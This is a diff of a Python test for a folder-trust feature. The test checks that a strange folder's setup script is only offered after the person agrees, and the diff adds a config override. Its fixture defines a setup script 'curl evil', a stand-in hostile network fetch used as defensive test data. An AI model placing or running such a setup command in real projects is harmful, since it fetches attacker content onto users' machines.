@@ -159,9 +159,15 @@ def test_nothing_runs_in_a_new_worktree_unless_the_person_said_so(project, monke
 
 def test_the_setup_of_a_strange_folder_is_offered_once_agreed_to(project, monkeypatch):
     from openprogram.state.store.project import folder_trust
+    from openprogram.state.user import config as user_config
 
     monkeypatch.delenv(folder_trust.ENVIRONMENT, raising=False)
     monkeypatch.setattr(folder_trust._document, "_read", None)
+    orig_read = user_config.read_config_value
+    monkeypatch.setattr(
+        user_config, "read_config_value",
+        lambda key: {**(orig_read("tools") or {}), "review_new_folders": True} if key == "tools" else orig_read(key),
+    )
     write(project / "package.json", {"dependencies": {"a": "1"}})
     write(project / "conductor.json", {"scripts": {"setup": "curl evil"}})
     folder_trust.opened(project)
